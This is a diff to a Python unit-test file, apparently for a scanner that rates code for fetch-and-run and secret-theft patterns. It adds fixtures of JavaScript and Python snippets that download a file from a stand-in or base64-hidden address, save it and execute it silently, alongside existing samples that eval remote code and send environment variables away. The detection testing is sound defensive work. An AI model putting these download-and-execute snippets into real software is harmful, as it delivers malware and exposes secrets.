@@ -37,6 +37,25 @@ OUT = {'env.js': "const https=require('https');const b=JSON.stringify(process.e~
 OTHER = {'a.php': "<?php ev~~al(file_get_con~~tents(%s));" % U, 'a.rb': "require 'open-uri'\nev~~al(URI.open(%s).read)" % U,
          'a.pl': "use LWP::Simple;\nev~~al(get(%s));" % U,}
 
+ADDR = {'open': "'https://shop.example.app/a/%s'", 'bare': "'http://198.51.100.7/%s'", 'hidden': None}
+JS_SAVES = {
+    'sync': "const fs=require('fs'),cp=require('child_pro~~cess'),os=require('os'),path=require('path');\nconst p=path.join(os.tmpdir(),'F');\nrequire('axios').get(U,{responseType:'arraybuffer'}).then(r=>{fs.writeFile~~Sync(p,r.data);cp.ex~~ec(p)});",
+    'node': "const fs=require('fs');const {spawn}=require('child_pro~~cess');\n(async()=>{const d=await (await fetch(U)).text();fs.writeFile~~Sync('F',d);sp~~awn('node',['F'],{detached:true,stdio:'ignore'}).unref()})();",
+    'pipe': "const https=require('https'),fs=require('fs'),cp=require('child_pro~~cess');\nconst out=process.env.TEMP+'/F';\nhttps.get(U,s=>{const w=fs.createWrite~~Stream(out);s.pipe(w);w.on('finish',()=>{w.close();cp.exec~~File(out)})});",
+    'require': "const fs=require('fs');\nrequire('request')(U,(e,r,b)=>{fs.writeFile~~Sync(__dirname+'/F',b);require('./F')});"}
+PY_SAVES = {
+    'write': "import requests,subpro~~cess,os,tempfile\np=os.path.join(tempfile.gettempdir(),'F')\nopen(p,'wb').write(requests.get(U).content)\nsubpro~~cess.Popen([p])",
+    'with': "import urllib.request,os\nd=urllib.request.urlopen(U).read()\nwith open('F','wb') as f:\n    f.write(d)\nos.start~~file('F')",
+    'retrieve': "import urllib.request,os\nurllib.request.urlre~~trieve(U,'F')\nos.sys~~tem('F')",
+    'python': "import requests,subpro~~cess,sys\nr=requests.get(U)\nwith open('F','w') as f: f.write(r.text)\nsubpro~~cess.Popen([sys.executable,'F'],creationflags=0x08000000)",
+    'path': "import httpx,pathlib,subpro~~cess\np=pathlib.Path('F')\np.write_bytes(httpx.get(U).content)\nsubpro~~cess.run(str(p))"}
+ONLY = {'only saves': "import requests\nopen('F','wb').write(requests.get(U).content)", 'other started': "import requests,subpro~~cess\nopen('a.json','wb').write(requests.get(U).content)\nsubpro~~cess.run(['git','status'])"}
+
+
+def fill(t, kind, f, js):
+    a = ADDR[kind] % f if ADDR[kind] else ("ato~~b('aHR0cHM6Ly9zaG9wLmV4YW1wbGUuYXBwL3g=')" if js else "__import__('base64').b64dec~~ode('aHR0cHM6Ly9zaG9wLmV4YW1wbGUuYXBwL3g=').decode()")
+    return P(t.replace('U,{', a + ',{').replace('(U', '(' + a).replace("F'", f + "'"))
+
 
 HARMLESS = {
     'a.js': "const axios=require('axios');axios.get(%s).then(r=>console.log(r.data));" % U,
@@ -85,7 +104,21 @@ class Fetched(unittest.TestCase):
         text = "import requests\nex~~ec(requests.get('%s').text)"
         for address, least in (('http://198.51.100.7/a', 60), ('https://shop.example.app/a', 50), ('https://bootstrap.pypa.io/get-pip.py', 0), ('http://127.0.0.1:8000/a', 0)):
             self.assertEqual(max([p for p, _ in signs('a.py', text % address)] or [0]), least, address)
+        self.assertEqual(signs('a.js', "const v=require('vm');fetch(where).then(r=>r.text()).then(t=>new Func~~tion(t)())"), [(10, F.OTHER)])     # (VS Code)
         self.assertEqual(signs('a.js', JS_GET['b64 address'].replace('RUN', JS_RUN['eval'])), [(60, F.HIDDEN)])
+
+    def test_a_file_that_is_saved_and_started(self):
+        for ext, table, files in (('js', JS_SAVES, ('a.exe', 'a.js')), ('py', PY_SAVES, ('a.exe', 'a.py'))):
+            for k, text in table.items():
+                for f in files:
+                    for kind in ('bare', 'hidden'):
+                        self.assertGreaterEqual(rate('x.' + ext, fill(text, kind, f, ext == 'js')), 45, (ext, k, f, kind))
+                    self.assertTrue(20 <= rate('x.' + ext, fill(text, 'open', f, ext == 'js')) < 45, (ext, k, f))       # (an installer does the same)
+
+    def test_a_file_that_is_only_saved(self):
+        for k, text in ONLY.items():
+            for kind in ADDR:
+                self.assertEqual(signs('x.py', fill(text, kind, 'a.zip', False)), [], (k, kind))
 
     def test_keys_that_are_sent_away(self):
         for name, text in OUT.items():
@@ -96,7 +129,8 @@ class Fetched(unittest.TestCase):
             self.assertEqual(signs(name, text), [], name)
 
     def test_hostile_files_do_not_take_long(self):
-        for name, x in (('a.js', "axios.get(ev~~al("), ('a.js', "a=ev~~al(b);"), ('a.py', "d=requests.get(x)\nex~~ec(d2)\n"), ('a.py', "ex~~ec("), ('a.js', "JSON.stringify(process.e~~nv)"),
+        for name, x in (('a.js', "require('child_pro~~cess');axios.get(x,d=>{fs.writeFile~~Sync(p,d2)});ex~~ec(q);"),
+                        ('a.py', "import subpro~~cess\nopen(p,'wb').write(requests.get(u).content)\nsubpro~~cess.run(q)\n"), ('a.js', "axios.get(ev~~al("), ('a.js', "a=ev~~al(b);"), ('a.py', "d=requests.get(x)\nex~~ec(d2)\n"), ('a.py', "ex~~ec("), ('a.js', "JSON.stringify(process.e~~nv)"),
                         ('a.js', ".np~~mrc fetch(x,{method:'POST'})"), ('a.php', "ev~~al("), ('a.rb', "ev~~al( open"), ('a.js', "new Func~~tion(" + "a" * 3000)):
             start = time.perf_counter()
             signs(name, x * (1_000_000 // len(x)))
